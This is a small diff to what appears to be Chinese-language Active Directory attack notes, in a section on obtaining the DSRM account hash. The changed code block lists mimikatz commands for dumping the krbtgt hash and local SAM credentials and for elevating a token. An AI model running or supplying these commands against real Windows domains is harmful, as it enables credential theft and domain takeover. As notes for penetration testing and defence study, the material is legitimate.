@@ -293,7 +293,7 @@ _获取DSRM账户哈希_
 ```
 mimikatz # lsadump::lsa /patch /name:krbtgt
 或
-mimikatz # token:<REDACTED>
+mimikatz # token::elevate
 mimikatz # lsadump::sam
 ```
 
